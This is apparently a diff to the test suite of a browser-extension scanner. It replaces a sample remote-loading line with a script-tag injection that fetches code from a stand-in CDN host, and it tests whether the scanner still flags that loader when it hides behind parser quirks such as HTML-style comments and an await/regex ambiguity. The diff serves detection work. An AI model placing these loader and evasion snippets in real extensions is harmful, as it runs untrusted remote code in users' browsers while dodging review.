@@ -8,7 +8,7 @@ import { blob, source, zip } from "./build";
 const base = { manifest_version: 3, name: "Test", version: "1.0" };
 const run = (manifest: object, files: Record<string, string | object> = {}) => analyse(source({ "manifest.json": { ...base, ...manifest }, ...files }));
 const ids = (r: Report) => r.findings.map((f) => f.id);
-const evil = "importScripts('https://cdn.example.net/x.js')";
+const evil = "const s=document.createElement('script');s.src='https://cdn.example.net/x.js';document.head.append(s)";
 
 test("the checksum matches the standard test vector", () => expect(crc32(new TextEncoder().encode("123456789"))).toBe(0xcbf43926));
 
@@ -112,7 +112,7 @@ test("a ZIP field that renames files on install is refused", async () => {
 
 test.each([
   ["a comment that only modules lack", `var x=0,y=0;x<!--y/*\n;${evil}\n/**/`],
-  ["the word await", "await/importScripts('https://cdn.example.net/x.js')/g"],
+  ["the word await", "await/(document.createElement('script').src='https://cdn.example.net/x.js')/g"],
   ["syntax browsers accept and the parser doesn't", `if(0)f()=1;${evil}`],
 ])("code can't hide behind %s", async (_, code) => expect(ids(await only(code))).toContain("remote-script"));
 
